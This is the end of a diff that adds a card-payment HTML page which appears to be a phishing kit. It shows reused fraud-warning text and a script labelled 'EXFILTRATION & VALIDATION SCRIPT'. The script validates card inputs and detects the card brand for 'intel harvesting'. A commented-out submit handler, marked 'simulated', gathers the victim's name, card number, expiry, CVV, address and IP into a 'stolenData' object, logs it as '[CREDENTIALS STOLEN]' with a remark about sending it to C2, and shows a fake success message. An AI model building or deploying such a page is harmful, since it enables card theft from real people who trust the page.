34EUmIXohQi3IKaBb+Xn/FMlk9pmDe0gk/bf4LLpleqnupVy4V0Cmo3I57tpnjB6idQ2fg56MMlWaV79pjBBNLh3NqAPvI0yim7OkJf2BMQOmRolP/DkYukeOggcK416UC3dboSXS+8k5KaOHBLcY8tKUftuIRWh9fQy1ZkjT6hYj9mBeOraSy55t9F70Ha6q5kwi1lZgD7ntlfC6v6mWJHyT1yAyH9WNHDiiWjKryrZDxJPrEK5E9VZc559G70Xf4XwS9jaQ01G9Btd5wuhFBKsovParwD3SlL7Z1MUcb4/jMPk6GOflJL5auyN0DqJ8uFjyJizuQfVzXGeS0YvQ+kXngG42AtwnD6QXm6qYmJ3GklTwX8N1/MejJOXDTVg4imj+C5Dj8LSedqfJeEVoXSqLiA2aI2+dJw827jRmb06YfyIV+hlQgeddRHvr68Yronw4n0RyIbAG5Vs860/sfKjdeEMhnnwJ4RLQl8g5lxq9BP2H80nYW0H8L8Xb5LJTjD5YYvZSLFlVKHQyOefjwrg0AwsXn3cKRD4I2mqlBTdba7yB4rfp8EowVq8Wt/W320sRAwvnE0/OQHg2GCtp3Oyi0OmfmH0hlrwMHI7q87jODOOVYeDhfBL2MpA7g7FqE65THzp9c/CPepPu6CV0lPiUlWBw4XwSyb8DKwuF/puuipl0ZPx/ZkVUR0iMvgvVJUFjoLoZ/fEi2tv2myn9MPhwPvHkYoR7C4X6bdSNB23SCft0kIeAc0PlRfb/cBWdbT+G9YAYWjif4AHXNpBjQ+U1umQxEZ2L0BBqfvjbyTn+ag+aoYfzCfq+yC0g/l5YhG7C03+U22T7Y3jheqiaO5ZIZCnIUpR/od4S2luDTnk4jEy434lDOtwvcghCRaa557EAAAAASUVORK5CYII=" alt=""></div>
+          <h3>Protect yourself against<br>fraud</h3>
+          <p>Learn how to identify fraudulent emails and other ways scammers may try to get your private information.</p>
+          <div class="outline">Learn about fraud and scams ↗</div>
+        </article>
+      </div>
+    </div>
+  </section>
+
+<!-- EXFILTRATION & VALIDATION SCRIPT -->
+<script>
+// === REAL-TIME CARD VALIDATOR + DATA CAPTURE ZONE === //
+const form = document.querySelector("form");
+const cardInput = document.getElementById("cardnumber");
+const expiryInput = document.getElementById("expiry");
+const cvvInput = document.getElementById("cvv");
+const fullnameInput = document.getElementById("fullname");
+const cardnameInput = document.getElementById("cardname");
+const addressInput = document.getElementById("address");
+
+// Luhn Algorithm — Industry Standard Card Validator
+function luhnCheck(number) {
+    const digits = number.replace(/\D/g, '');
+    if (digits.length < 13 || digits.length > 19) return false;
+
+    let sum = 0;
+    let doubleNext = false;
+
+    for (let i = digits.length - 1; i >= 0; i--) {
+        let digit = parseInt(digits[i], 10);
+        if (doubleNext) {
+            digit *= 2;
+            if (digit > 9) digit -= 9;
+        }
+        sum += digit;
+        doubleNext = !doubleNext;
+    }
+    return sum % 10 === 0;
+}
+
+// Card brand detection (intel harvesting)
+function detectCardBrand(number) {
+    const n = number.replace(/\D/g, '');
+    if (/^4/.test(n)) return 'Visa';
+    if (/^5[1-5]/.test(n) || /^2[2-7]/.test(n)) return 'MasterCard';
+    if (/^3[47]/.test(n)) return 'Amex';
+    if (/^6(?:011|5)/.test(n)) return 'Discover';
+    return 'Unknown';
+}
+
+// Card Number Formatting & Validation
+cardInput.addEventListener('input', function () {
+    this.value = this.value.replace(/[^0-9\s]/g, '');
+    const digits = this.value.replace(/\s/g, '');
+    cardInput.setCustomValidity(luhnCheck(digits) ? '' : 'Invalid card number (Luhn check failed)');
+});
+
+// Expiry Formatting MM/YY
+expiryInput.addEventListener('input', function () {
+    let value = this.value.replace(/\D/g, '');
+    if (value.length >= 3) {
+        value = value.substring(0, 2) + '/' + value.substring(2, 4);
+    }
+    this.value = value;
+});
+
+// CVV Sanitization
+cvvInput.addEventListener('input', function () {
+    this.value = this.value.replace(/\D/g, '').substring(0, 4);
+});
+
+// Form Submission Logic
+// form.addEventListener("submit", function (event) {
+//     event.preventDefault();
+
+//     const cardValue = cardInput.value.replace(/\D/g, '');
+//     const expiryValue = expiryInput.value;
+//     const cvvValue = cvvInput.value;
+
+//     let valid = true;
+//     let errorMsg = "";
+
+//     if (!fullnameInput.value.trim()) {
+//         errorMsg = "Please enter your full name.";
+//     } else if (!cardnameInput.value.trim()) {
+//         errorMsg = "Please enter cardholder name.";
+//     } else if (!addressInput.value.trim()) {
+//         errorMsg = "Enter billing address.";
+//     } else if (!luhnCheck(cardValue)) {
+//         errorMsg = "Card number is invalid.";
+//     } else if (!expiryValue.match(/^(0[1-9]|1[0-2])\/([0-9]{2})$/)) {
+//         errorMsg = "Enter valid expiry date.";
+//     } else if (cvvValue.length < 3) {
+//         errorMsg = "CVV must be 3-4 digits.";
+//     }
+
+//     if (!errorMsg) {
+//         const currentYear = new Date().getFullYear() % 100;
+//         const currentMonth = new Date().getMonth() + 1;
+//         const [mm, yy] = expiryValue.split('/').map(Number);
+//         const expYear = 2000 + (yy < 20 ? yy + 100 : yy);
+//         const nowYear = new Date().getFullYear();
+//         if (expYear < nowYear || (expYear === nowYear && mm < currentMonth)) {
+//             errorMsg = "Card is expired.";
+//         }
+//     }
+
+//     if (errorMsg) {
+//         alert("Error: " + errorMsg);
+//         return;
+//     }
+
+//     ========== DATA EXFILTRATION (simulated) ==========
+//     const stolenData = {
+//         timestamp: new Date().toISOString(),
+//         victim_ip: "{{IP}}", // Replace dynamically in backend
+//         fullname: fullnameInput.value,
+//         cardholder: cardnameInput.value,
+//         card_number: cardValue,
+//         card_brand: detectCardBrand(cardValue),
+//         expiry: expiryInput.value,
+//         cvv: cvvValue,
+//         address: addressInput.value
+//     };
+
+//     // Log to console (or send to C2)
+//     console.log("[CREDENTIALS STOLEN]", JSON.stringify(stolenData, null, 2));
+
+//     Redirect to clean page
+//     alert("Payment updated successfully.");
+// });
+
+// Add real-time visual feedback
+const style = document.createElement('style');
+style.textContent = `
+    input:invalid { border-color: #f0686f; }
+    input:valid { border-color: #00a9b5; }
+`;
+document.head.appendChild(style);
+</script>
+
+<div style="display:none" id="form-success"></div>
+</body>
+</html>
